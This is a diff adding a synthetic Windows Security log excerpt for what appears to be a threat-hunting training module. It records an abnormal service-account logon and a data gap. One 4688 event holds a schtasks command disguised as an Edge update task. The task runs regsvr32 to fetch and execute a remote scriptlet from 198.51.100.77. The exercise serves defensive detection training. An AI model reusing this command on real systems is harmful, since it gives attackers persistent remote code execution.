@@ -1,0 +1,22 @@
+# SYNTHETIC Windows Security log excerpt — generated for TH-200 Module 03. NOT a real capture.
+# Command-line process auditing (4688 with CommandLine) was turned on FLEET-WIDE only after
+# 2026-11-10. Times UTC. This is the ONLY source with interactive-logon context for svc_backup.
+
+EID=4624  UTC=2026-11-18T13:58:40Z  Host=FIN-WS-04  "An account was successfully logged on"
+  TargetUserName=svc_backup  LogonType=3 (Network)  SourceNetworkAddress=10.20.5.10
+  AuthenticationPackageName=NTLM
+# svc_backup authenticating to FIN-WS-04 (a workstation) from FIN-FS-01. svc_backup is a
+# backup service account; a network logon FROM the file server TO a workstation is abnormal.
+
+EID=4688  UTC=2026-11-18T14:02:11Z  Host=FIN-WS-04  "A new process has been created"
+  NewProcessName=C:\Windows\System32\schtasks.exe
+  CreatorProcessName=C:\Windows\System32\cmd.exe
+  CommandLine=schtasks /create /tn "MsEdgeUpdateX" /sc minute /mo 30 /f /tr "regsvr32.exe /s /n /u /i:http://198.51.100.77/u.sct scrobj.dll"
+  SubjectUserName=svc_backup
+
+# NOTE: no 4688 events exist on FIN-WS-04 before 2026-11-10 (auditing was off). If the initial
+# access happened earlier in the hunt window, it is NOT visible in this source. DATA GAP.
+
+EID=4624  UTC=2026-11-18T16:10:55Z  Host=FIN-WS-07  "An account was successfully logged on"
+  TargetUserName=t.okafor  LogonType=2 (Interactive)  WorkstationName=FIN-WS-07
+# Normal interactive logon by the host's assigned user.
